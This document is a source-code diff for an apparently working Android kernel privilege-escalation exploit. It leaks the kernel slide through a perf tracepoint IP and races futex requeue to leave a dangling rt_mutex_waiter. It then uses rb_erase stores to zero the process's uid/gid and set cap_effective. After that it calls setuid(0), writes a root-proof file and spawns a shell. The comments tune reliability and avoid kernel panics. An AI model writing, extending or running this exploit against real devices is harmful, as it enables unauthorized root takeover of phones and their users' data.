@@ -535,8 +535,11 @@ static uint64_t slide_chain_payva;
 static uint64_t slide_chain_cred;
 static int slide_chain_verify;
 static int slide_chain_phase, slide_chain_done;
+static int slide_chain_parent_target = 0;  /* 0 = the race child (3 fires) */
 static volatile uint64_t slide_chain_wp, slide_chain_wl;
+static uint64_t slide_chain_caps_want;
 static volatile int slide_chain_active;
+static atomic_int slide_chain_finished;
 static int slide_chain_fires;
 
 #define CHAIN_TASKS_OFF    0x540ULL
@@ -551,54 +554,101 @@ static int slide_chain_fires;
 #define CHAIN_PAGE_OFFSET  0xffffffc000000000ULL
 #define CHAIN_PTE_MASK     0x0000fffffffff000ULL
 
+static uint64_t slide_chain_last_by_step[16];
+static int slide_chain_last_valid_by_step[16], slide_chain_retry;
+/* Every accepted value, so a fire that misses can be caught: a missed fire
+ * leaves the boot_id slot on the previous step's target, which serves the
+ * previous step's value again - a pointer that passes the range check and
+ * is only obvious because it duplicates an earlier step. (Device runs 7
+ * and 10 of the 2026-11-10 batch both accepted the *node* address as the
+ * cred, then stored cap_effective into task+0x540+0x38.) */
+static uint64_t slide_chain_seen[24];
+static int slide_chain_seen_n;
+
+static int slide_chain_stale(uint64_t v) {
+  for (int i = 0; i < slide_chain_seen_n; i++)
+    if (slide_chain_seen[i] == v)
+      return 1;
+  return 0;
+}
+
+/* A missed fire leaves the data slot on its previous target, so an exact
+ * repeat of the same step's previous value means nothing landed. Pointer
+ * steps must return a canonical kernel VA; the comm step must not. */
+static int slide_chain_bad(uint64_t v, int step) {
+  if (step == 5 || step == 8)
+    return 0; /* compared exactly by the caller, never a pointer step */
+  int comm_step = (step == 1 && slide_chain_verify &&
+                   !slide_chain_parent_target);
+  if (step < 16 && slide_chain_last_valid_by_step[step] &&
+      v == slide_chain_last_by_step[step])
+    return 1;
+  if (step < 3 && slide_chain_stale(v))
+    return 1; /* a repeat of an earlier step's value: this fire missed */
+  if (comm_step)
+    return v >= KERNELSNITCH_IDENTITY_START;  /* comm is ASCII, never a VA */
+  return v < KERNELSNITCH_IDENTITY_START;     /* pointer steps */
+}
+
+/* Which phases carry a store (rather than a read through the boot_id
+ * gadget). Getting this wrong silently turns a store into a read of
+ * address 0, which is how the phase 9/10 fires were mis-stamped. */
+static int slide_chain_is_store(int ph) {
+  return ph == 3 || ph == 4 || ph == 6 || ph == 9 || ph == 10;
+}
+
 static uint64_t slide_chain_addr(void) {
   switch (slide_chain_phase) {
   case 0:
     return slide_chain_node + CHAIN_TASKS_PREV;
   case 1:
+    if (slide_chain_parent_target)
+      return slide_chain_task + CHAIN_REAL_PARENT;
     return slide_chain_verify ? slide_chain_task + CHAIN_COMM_OFF
                               : slide_chain_task + CHAIN_CRED_OFF;
   case 2:
     return slide_chain_task + CHAIN_CRED_OFF;
+  case 5:
+    return slide_chain_cred + CRED_CAP_EFF_OFF;
+  case 8:
+    return slide_chain_wl; /* control: read the store's target instead */
   default:
-    return 0; /* write phases carry no address */
+    return 0; /* the store phases carry no read address */
   }
-}
-
-static uint64_t slide_chain_last_by_step[16];
-static int slide_chain_last_valid_by_step[16], slide_chain_retry;
-
-/* A missed fire leaves the data slot on the previous target, and a fire
- * whose stamp landed on a stale frame serves zeros. Poisoners:
- *   - pointer steps (0,2,4..9) must return a canonical kernel VA;
- *   - comm steps (1,3) legitimately return small ASCII qwords, so they
- *     only reject an exact repeat of the same step's previous value.
- * A repeat at any step means the fire did not update the slot. */
-static int slide_chain_bad(uint64_t v, int step) {
-  int comm_step = (step == 1 && slide_chain_verify);
-  if (!comm_step && v < 0xffffff8000000000ULL)
-    return 1;
-  if (comm_step && v >= 0xffffff8000000000ULL)
-    return 1; /* a comm qword is ASCII, never a kernel pointer */
-  if (step < 16 && slide_chain_last_valid_by_step[step] &&
-      v == slide_chain_last_by_step[step])
-    return 1;
-  return 0;
 }
 
 static void slide_chain_arm(int phase) {
   switch (phase) {
   case 3:
-    /* uid/gid = 0 (offset 4 covers uid and gid). P = 0 takes the
-     * parent==0 erase branch: one store, no second dereference. */
+    /* uid/gid = 0. P = 0 takes rb_erase_cached's parent==0 branch: one
+     * store, *(T) = 0, no second dereference (its tree-root write lands
+     * in the zeroed mirror page). Every non-zero P makes the erase read
+     * *(P+0x10) as an rb parent, and that read is what faulted on every
+     * caps fire so far. */
+    if (getenv("GHOSTLOCK_STOREREAD")) {
+      /* control: the 3rd fire reads the target instead of storing to it */
+      slide_chain_wl = slide_chain_cred + CRED_UID_OFF;
+      slide_chain_phase = 8;
+      break;
+    }
+    if (getenv("GHOSTLOCK_SAFESTORE")) {
+      /* control: the same P=0 store aimed at a zeroed page instead of the
+       * cred, to separate "store panics" from "cred change panics". */
+      slide_chain_wl = SLIDE_MIRROR_LOCK_IMAGE + slide_slide + 0x800ULL;
+      slide_chain_wp = 0;
+      break;
+    }
     slide_chain_wl = slide_chain_cred + CRED_UID_OFF;
     slide_chain_wp = 0;
     break;
   case 4:
-    /* cap_effective = CAPS_VALUE_VA & 0x3fffffffff. The gadget stores
-     * P itself, so the mask is the low 38 bits of a linear-map VA. */
+    /* cap_effective = the low 38 bits of P, and P doubles as the rb
+     * parent, so it must be mapped with P+0x10 readable: the image's
+     * verified-zero .bss tail (link 0xc100000 + 0x1ff) gives caps
+     * 0..8 (CHOWN..SETPCAP) plus 20/26/27. */
+    slide_chain_caps_want = SLIDE_MIRROR_LOCK_IMAGE + slide_slide + 0x1ffULL;
     slide_chain_wl = slide_chain_cred + CRED_CAP_EFF_OFF;
-    slide_chain_wp = CAPS_VALUE_VA;
+    slide_chain_wp = slide_chain_caps_want;
     break;
   }
   slide_chain_phase = phase;
@@ -608,31 +658,51 @@ static void slide_chain_feed(uint64_t v) {
   int step = slide_chain_phase;
   if (slide_chain_done)
     return;
+  if (step == 8) {
+    pr_success("slide CHAIN readT=%016llx (3rd fire was a READ)\n",
+               (unsigned long long)v);
+    slide_chain_done = 1;
+    return;
+  }
+  if (step == 5) {
+    if (v == slide_chain_caps_want) {
+      pr_success("slide CHAIN ROOT cred=%016llx task=%016llx "
+                 "cap_eff=%016llx (readback)\n",
+                 (unsigned long long)slide_chain_cred,
+                 (unsigned long long)slide_chain_task,
+                 (unsigned long long)v);
+      slide_chain_done = 1;
+    } else {
+      pr_warning("slide CHAIN caps readback=%016llx (store missed)\n",
+                 (unsigned long long)v);
+    }
+    return;
+  }
   if (step >= 3) {
-    /* write phases: the boot_id slot is not the target, so there is no
-     * readback; advance unconditionally */
-    pr_success("slide CHAIN WRITE ph=%d val=%016llx at=%016llx cred=%016llx\n",
+    /* A store carries no readback of its own. */
+    pr_success("slide CHAIN WRITE ph=%d val=%016llx at=%016llx "
+               "cred=%016llx\n",
                step, (unsigned long long)slide_chain_wp,
                (unsigned long long)slide_chain_wl,
                (unsigned long long)slide_chain_cred);
-    if (step >= 4) {
-      pr_success("slide CHAIN ROOT cred=%016llx task=%016llx caps=%08llx\n",
-                 (unsigned long long)slide_chain_cred,
-                 (unsigned long long)slide_chain_task,
-                 (unsigned long long)(CAPS_VALUE_VA & 0x3fffffffffULL));
-      slide_chain_done = 1;
+    if (step == 3 && getenv("GHOSTLOCK_CAPSWRITE")) {
+      slide_chain_arm(4);
       return;
     }
-    slide_chain_arm(step + 1);
+    slide_chain_done = 1;
+    return;
+    if (getenv("GHOSTLOCK_CAPSREAD")) {
+      slide_chain_arm(5);
+      return;
+    }
+    slide_chain_done = 1;
     return;
   }
   if (slide_chain_bad(v, step)) {
-    if (++slide_chain_retry <= 8) {
-      pr_warning("slide CHAIN miss step=%d retry=%d val=%016llx\n", step,
-                 slide_chain_retry, (unsigned long long)v);
-      return;
-    }
-    pr_warning("slide CHAIN give up step=%d val=%016llx\n", step,
+    /* Do not retry on the same dangle: each extra fire walks pi trees the
+     * previous fire already corrupted. Abort, park, and let the parent fork
+     * a fresh child with a fresh dangle. */
+    pr_warning("slide CHAIN miss step=%d val=%016llx (abort)\n", step,
                (unsigned long long)v);
     slide_chain_done = -1;
     return;
@@ -642,13 +712,30 @@ static void slide_chain_feed(uint64_t v) {
     slide_chain_last_by_step[step] = v;
     slide_chain_last_valid_by_step[step] = 1;
   }
+  if (step < 3 && slide_chain_seen_n < 24)
+    slide_chain_seen[slide_chain_seen_n++] = v;
   switch (step) {
   case 0:
     slide_chain_node = v;
     slide_chain_task = v - CHAIN_TASKS_OFF;
+    if (getenv("GHOSTLOCK_CHAIN")) {
+      /* The newest task is this child's own waiter thread, which shares
+       * the process cred, so the steps below patch OUR cred. */
+      pr_success("slide CHAIN task=%016llx\n",
+                 (unsigned long long)slide_chain_task);
+    }
     slide_chain_phase = 1;
     break;
   case 1:
+    if (slide_chain_parent_target) {
+      /* The newest task is a thread of the race child; its real_parent is
+       * the process that forked it, i.e. THIS task. */
+      slide_chain_task = v;
+      pr_success("slide CHAIN parent task=%016llx\n",
+                 (unsigned long long)v);
+      slide_chain_phase = 2;
+      break;
+    }
     if (slide_chain_verify) {
       if (v == CHAIN_CHILD_VAL || v == CHAIN_COMM_VAL) {
         slide_chain_phase = 2;
@@ -657,13 +744,36 @@ static void slide_chain_feed(uint64_t v) {
                    (unsigned long long)v);
         slide_chain_phase = 0;
       }
-    } else {
-      slide_chain_cred = v;
-      pr_success("slide CHAIN cred=%016llx task=%016llx\n",
-                 (unsigned long long)slide_chain_cred,
-                 (unsigned long long)slide_chain_task);
-      slide_chain_arm(3);
+      break;
     }
+    slide_chain_cred = v;
+    if (getenv("GHOSTLOCK_CHAIN")) {
+      /* Store value q0 must be a *mapped* address: with a small value the
+       * erase takes rb_erase's parent == 0 branch, which writes the target
+       * into the tree root - for the pi_tree erase that is the real task's
+       * pi_waiters.rb_node, and the next pi walk panics on it. A zeroed
+       * .bss page keeps the walk harmless and its low 38 bits are the caps
+       * mask reported in cap_effective. */
+      /* Store value q0 doubles as an rb parent that the erase walks up
+       * through, so it must point at zeroed memory: the image .bss tail
+       * page. Its low 38 bits then are the caps mask (0..8: CHOWN..
+       * SETPCAP, plus 20/26/27). */
+      slide_chain_caps_want = SLIDE_MIRROR_LOCK_IMAGE + slide_slide + 0x1ffULL;
+      slide_chain_wl = slide_chain_cred + CRED_CAP_EFF_OFF;
+      slide_chain_wp = slide_chain_caps_want;
+      slide_chain_phase = 4;
+      pr_success("slide CHAIN cred=%016llx task=%016llx caps_at=%016llx "
+                 "value=%016llx\n",
+                 (unsigned long long)slide_chain_cred,
+                 (unsigned long long)slide_chain_task,
+                 (unsigned long long)slide_chain_wl,
+                 (unsigned long long)slide_chain_wp);
+      break;
+    }
+    pr_success("slide CHAIN cred=%016llx task=%016llx\n",
+               (unsigned long long)slide_chain_cred,
+               (unsigned long long)slide_chain_task);
+    slide_chain_arm(3);
     break;
   case 2:
     slide_chain_cred = v;
@@ -827,8 +937,7 @@ static void slide_stamp_build(int k) {
       q[0] = (uint64_t)strtoull(qe, NULL, 16);
       q[3] = q[0];
     }
-    if (slide_chain_active && slide_chain_phase >= 3 &&
-        slide_chain_phase <= 4) {
+    if (slide_chain_active && slide_chain_is_store(slide_chain_phase)) {
       /* Write phase, shape re-derived from rb_erase_cached @0xffffff80
        * 0994b89c: node = waiter->tree_entry (x0), root = &lock->waiters.
        * With rb_right (q1) == NULL and rb_left (q2) == T the erase takes
@@ -1055,6 +1164,7 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
       slide_chain_fires = 4000;
       slide_chain_node = SLIDE_INIT_TASK_IMAGE + slide_slide;
       slide_chain_verify = getenv("GHOSTLOCK_VERIFY") != NULL;
+      slide_chain_parent_target = getenv("GHOSTLOCK_CHAIN_PARENT") != NULL;
       slide_chain_phase = 0;
       slide_chain_payva = strtoull(getenv("GHOSTLOCK_PAYVA") ?: "0", NULL, 16);
       slide_chain_done = 0;
@@ -1259,6 +1369,22 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
       atomic_store(&slide_stamp_hold, 0);
       usleep(20000);
     chain_next_fire:;
+      /* The chain sets slide_consume_stop as soon as it is done. Without
+       * this check the loop fired again, and the extra walk (the stamped
+       * waiter is already gone) panicked before the parent could read the
+       * result back. */
+      if (atomic_load(&slide_consume_stop)) {
+        if (slide_chain_active) {
+          /* This thread must NEVER return: pthread exit runs do_exit,
+           * which walks pi_blocked_on and tears down the dangling
+           * rt_mutex_waiter - that walk is the post-chain panic. Park
+           * syscall-free and let the process main thread finish. */
+          atomic_store(&slide_chain_finished, 1);
+          for (;;)
+            __asm__ volatile("yield" ::: "memory");
+        }
+        break;
+      }
     }
     if (bootid_fd >= 0) {
       close(bootid_fd);
@@ -1571,8 +1697,80 @@ void slide_child_leak_stext(void) {
    * remove_waiter() cleared the wrong task's pi_blocked_on = the dangle
    * formed; -EAGAIN/-EINVAL = the waiter's timeout won the race and
    * nothing dangles; 0/1 = requeue succeeded (no cycle seen). */
-  pr_info("slide child requeue ret=%ld errno=%d\n", rq_ret, errno);
+  int rq_err = errno;
+  pr_info("slide child requeue ret=%ld errno=%d\n", rq_ret, rq_err);
 
+  /* Only EDEADLK means the dangle formed (remove_waiter cleared the wrong
+   * task's pi_blocked_on). 0/1 = the requeue completed without the cycle,
+   * EAGAIN/EINVAL = the waiter's timeout won: nothing dangles, so the
+   * walk would run against a LIVE rt_waiter on the stamper's stack and
+   * corrupt it (that is the fire-1 panic in the lost-race runs). Leave
+   * without firing and let the parent fork a fresh attempt. */
+  if (rq_ret != -1 || rq_err != EDEADLK) {
+    pr_warning("slide child no dangle (ret=%ld errno=%d), aborting "
+               "attempt\n", rq_ret, rq_err);
+    return;
+  }
+
+  /* The chain patches THIS task's cred (step 0 walks to the newest task,
+   * which is this process), so the root check belongs here, not in the
+   * parent. */
+  if (getenv("GHOSTLOCK_CHAIN")) {
+    while (!atomic_load(&slide_chain_finished))
+      __asm__ volatile("yield" ::: "memory");
+    if (atomic_load(&slide_chain_finished) > 0) {
+      uint64_t ce = slide_self_cap_eff();
+      pr_success("slide CHILD post uid=%d euid=%d gid=%d egid=%d "
+                 "cap_eff=%016llx\n",
+                 (int)getuid(), (int)geteuid(), (int)getgid(),
+                 (int)getegid(), (unsigned long long)ce);
+      if (getuid() == 0 || ce != 0) {
+        long r0 = syscall(SYS_setuid, 0);
+        long r1 = syscall(SYS_setfsuid, 0);
+        uint64_t ce2 = slide_self_cap_eff();
+        pr_success("slide CHILD setuid(0)=%ld errno=%d setfsuid(0)=%ld "
+                   "now uid=%d euid=%d fsuid=%d cap_eff=%016llx\n",
+                   r0, errno, r1, (int)getuid(), (int)geteuid(),
+                   (int)syscall(SYS_setfsuid, -1),
+                   (unsigned long long)ce2);
+        {
+          int rf = open("/data/local/tmp/rootproof",
+                        O_CREAT | O_WRONLY | O_TRUNC, 0644);
+          if (rf >= 0) {
+            char rb[128];
+            int rn = snprintf(rb, sizeof(rb),
+                              "uid=%d euid=%d pid=%d cap_eff=%016llx "
+                              "cap_eff_after=%016llx\n",
+                              (int)getuid(), (int)geteuid(), (int)getpid(),
+                              (unsigned long long)ce,
+                              (unsigned long long)ce2);
+            (void)write(rf, rb, (size_t)rn);
+            (void)fsync(rf);
+            close(rf);
+          }
+        }
+        pr_success("slide CHILD elevated proof=/data/local/tmp/rootproof\n");
+        /* A grandchild, not this process: exec would tear down the parked
+         * threads (do_exit walks the dangling pi chain and panics). */
+        pid_t g = fork();
+        if (g == 0) {
+          execl("/system/bin/sh", "sh", "-c",
+                "id; cat /proc/self/status | grep -E 'Uid|CapEff'; "
+                "echo ROOT-ID-DONE", (char *)NULL);
+          _exit(127);
+        }
+        for (int i = 0; i < 100; i++) {
+          int st = 0;
+          if (waitpid(g, &st, WNOHANG) == g)
+            break;
+          usleep(50000);
+        }
+      } else {
+        pr_warning("slide CHILD chain did not elevate (uid=%d cap_eff=%016llx)\n",
+                   (int)getuid(), (unsigned long long)ce);
+      }
+    }
+  }
   /* Park syscall-free instead of exiting: do_exit would tear down the
    * dangling pi chain and panic the boot, which would end a slide sweep.
    * The parent observes the write through /proc/sys/kernel/random/boot_id. */
@@ -1642,6 +1840,98 @@ static int slide_leak_from_dmesg(void) {
   return 1;
 }
 
+
+/* ---------------- exact slide via the perf tracepoint anchor ----------------
+ * A PERF_TYPE_TRACEPOINT event records the interrupted IP. On this build the
+ * tracepoint id 21 sample IP is always the fixup after the jopp springboard
+ * call in syscall_trace_enter:
+ *     0xffffff800808c144: bl jopp_springboard_blr_x8
+ *     0xffffff800808c148: <-- recorded IP, link address
+ * so slide = ip - 0xffffff800808c148 exactly, 4K-granular, no 2 MB grid.
+ * (tools/perf_leak.c uses the same anchor; the sct/jiffies prefetch oracle
+ * only moves in 2 MB steps and returned an impossible 0x200000 while the
+ * anchor said 0xa0000.) */
+#define SLIDE_TP_ANCHOR_ID 21
+#define SLIDE_TP_ANCHOR_IP 0xffffff800808c148ULL
+static uint64_t slide_tp_anchor(void)
+{
+  struct perf_event_attr attr;
+  memset(&attr, 0, sizeof(attr));
+  attr.type = PERF_TYPE_TRACEPOINT;
+  attr.size = sizeof(attr);
+  attr.config = SLIDE_TP_ANCHOR_ID;
+  attr.sample_period = 1;
+  attr.sample_type = PERF_SAMPLE_IP | PERF_SAMPLE_RAW;
+  attr.disabled = 0;
+  attr.exclude_user = 1;
+  int fd = (int)syscall(SYS_perf_event_open, &attr, 0, -1, -1, 0);
+  if (fd < 0) {
+    pr_warning("slide tp: open errno=%d\n", errno);
+    return ~0ULL;
+  }
+  long pg = sysconf(_SC_PAGESIZE);
+  void *buf = mmap(NULL, (size_t)pg * 9, PROT_READ | PROT_WRITE, MAP_SHARED,
+                   fd, 0);
+  if (buf == MAP_FAILED) {
+    close(fd);
+    return ~0ULL;
+  }
+  for (int i = 0; i < 64; i++) {
+    int f = open("/proc/self/stat", O_RDONLY | O_CLOEXEC);
+    if (f >= 0) {
+      char b[64];
+      (void)read(f, b, sizeof(b));
+      close(f);
+    }
+    int sk = socket(AF_INET, SOCK_DGRAM, 0);
+    if (sk >= 0)
+      close(sk);
+    (void)syscall(SYS_getpid);
+  }
+  struct perf_event_mmap_page *meta = buf;
+  char *data = (char *)buf + pg;
+  uint64_t head = meta->data_head, tail = 0;
+  uint64_t slide = ~0ULL;
+  int seen = 0;
+  while (tail < head && seen < 512) {
+    struct perf_event_header *h = (void *)(data + (tail % ((uint64_t)pg * 8)));
+    if (h->size == 0 || tail + h->size > head)
+      break;
+    if (h->type == PERF_RECORD_SAMPLE) {
+      uint64_t ip = *(uint64_t *)((char *)h + sizeof(*h));
+      seen++;
+      if (ip >= 0xffffff8000000000ULL && ip < 0xffffffc400000000ULL) {
+        uint64_t d = ip - SLIDE_TP_ANCHOR_IP;
+        if (d < 0x400000ULL && (d & 0xfffULL) == 0) {
+          slide = d;
+          break;
+        }
+      }
+    }
+    tail += h->size;
+  }
+  munmap(buf, (size_t)pg * 9);
+  close(fd);
+  return slide;
+}
+
+/* cap_effective of this process, or 0 when it could not be read. */
+uint64_t slide_self_cap_eff(void) {
+  int sf = open("/proc/self/status", O_RDONLY | O_CLOEXEC);
+  if (sf < 0)
+    return 0;
+  char sb[4096];
+  ssize_t sn = read(sf, sb, sizeof(sb) - 1);
+  close(sf);
+  if (sn <= 0)
+    return 0;
+  sb[sn] = 0;
+  char *ce = strstr(sb, "CapEff:");
+  if (!ce)
+    return 0;
+  return (uint64_t)strtoull(ce + 7, NULL, 16);
+}
+
 int slide_leak_kernel_base(void) {
   if (!getenv("GHOSTLOCK_NOKALLSYMS") &&
       (slide_leak_from_kallsyms() || slide_leak_from_dmesg())) {
@@ -1658,9 +1948,18 @@ int slide_leak_kernel_base(void) {
       pr_warning("slide forced by env: %016llx\n",
                  (unsigned long long)slide_slide);
     } else {
-      slide_slide = slide_perf_find_slide();
-      if (slide_slide == ~0ULL)
-        slide_slide = slide_oracle_find_slide();
+      /* Exact first: the tracepoint anchor is 4K-granular. The software
+       * counter sweep and the prefetch oracle both only move in 2 MB steps,
+       * so they can only confirm a slide that happens to be 2 MB aligned. */
+      slide_slide = slide_tp_anchor();
+      if (slide_slide != ~0ULL) {
+        pr_success("slide tp anchor: slide=%016llx\n",
+                   (unsigned long long)slide_slide);
+      } else {
+        slide_slide = slide_perf_find_slide();
+        if (slide_slide == ~0ULL)
+          slide_slide = slide_oracle_find_slide();
+      }
     }
   }
   if (slide_slide == ~0ULL) {
@@ -1687,6 +1986,38 @@ int slide_leak_kernel_base(void) {
              (unsigned long long)(SLIDE_RANDOM_BOOT_ID_DATA_IMAGE + slide_slide));
 #endif
   int max_attempts = getenv("GHOSTLOCK_TRY") ? 32 : SLIDE_MAX_ATTEMPTS;
+  if (getenv("GHOSTLOCK_CHAIN")) {
+    /* Each attempt gets its own fork, so each chain step runs on a virgin
+     * dangle with its own pi trees. A child that misses a step parks with
+     * its dangle (do_exit would tear it down and panic); the parent simply
+     * starts the next child and keeps watching for the proof file. */
+    for (int ca = 0; ca < 12; ca++) {
+      pid_t c = SYSCHK(fork());
+      if (c == 0) {
+        disable_rseq_for_thread();
+        log_slide_child_context();
+        slide_child_leak_stext();
+        _exit(1);
+      }
+      for (int t = 0; t < 100; t++) {
+        int rf = open("/data/local/tmp/rootproof", O_RDONLY | O_CLOEXEC);
+        if (rf >= 0) {
+          char rb[160];
+          ssize_t rn = read(rf, rb, sizeof(rb) - 1);
+          close(rf);
+          if (rn > 0) {
+            rb[rn] = 0;
+            pr_success("slide chain PROOF: %s", rb);
+            return 1;
+          }
+        }
+        usleep(100000);
+      }
+    }
+    pr_warning("slide chain: no proof after 12 children\n");
+    return 0;
+  }
+
   for (int attempt = 1; attempt <= max_attempts; attempt++) {
 #ifdef SLIDE_MIRROR_MODE
     /* z3q: the walk only dereferences fake_lock as an all-zero empty
@@ -1775,53 +2106,6 @@ int slide_leak_kernel_base(void) {
       pb[pn > 0 ? pn : 0] = 0;
       pr_info("slide probe: slide=%016llx bootid=%s\n",
               (unsigned long long)slide_slide, pb);
-    }
-    if (getenv("GHOSTLOCK_CHAIN")) {
-      /* The chain patched uid/gid and cap_effective in our own cred struct.
-       * uid is 0 but euid/fsuid are not: setfsuid(0) needs CAP_SETUID only
-       * (no LSM hook), and setuid(0) rebuilds a proper cred when the LSM
-       * allows it. Both are best-effort; CapEff proves the mask landed. */
-      pr_success("slide CHAIN parent uid=%d euid=%d gid=%d egid=%d\n",
-                 (int)getuid(), (int)geteuid(), (int)getgid(), (int)getegid());
-      if (getuid() == 0) {
-        long rf0 = syscall(SYS_setuid, 0);
-        long rf1 = syscall(SYS_setfsuid, 0);
-        pr_success("slide CHAIN setuid(0)=%ld errno=%d setfsuid(0)=%ld "
-                   "errno=%d now euid=%d fsuid=%d\n",
-                   rf0, errno, rf1, errno, (int)geteuid(),
-                   (int)syscall(SYS_setfsuid, -1));
-        {
-          int sf = open("/proc/self/status", O_RDONLY | O_CLOEXEC);
-          if (sf >= 0) {
-            char sb[4096];
-            ssize_t sn = read(sf, sb, sizeof(sb) - 1);
-            close(sf);
-            if (sn > 0) {
-              sb[sn] = 0;
-              char *ce = strstr(sb, "CapEff:");
-              if (ce) {
-                char *nl = strchr(ce, '\n');
-                if (nl)
-                  *nl = 0;
-                pr_success("slide CHAIN %s\n", ce);
-              }
-            }
-          }
-        }
-      }
-      if (getuid() == 0) {
-        int rf = open("/data/local/tmp/rootproof", O_CREAT | O_WRONLY |
-                          O_TRUNC, 0644);
-        if (rf >= 0) {
-          char rb[48];
-          int rn = snprintf(rb, sizeof(rb), "uid=%d euid=%d pid=%d\n",
-                            (int)getuid(), (int)geteuid(), (int)getpid());
-          (void)write(rf, rb, (size_t)rn);
-          (void)fsync(rf);
-          close(rf);
-        }
-        pr_success("slide CHAIN ROOT uid=0 proof=/data/local/tmp/rootproof\n");
-      }
     }
     if (changed) {
       /* The served bytes changed: with the buffer payload this is the
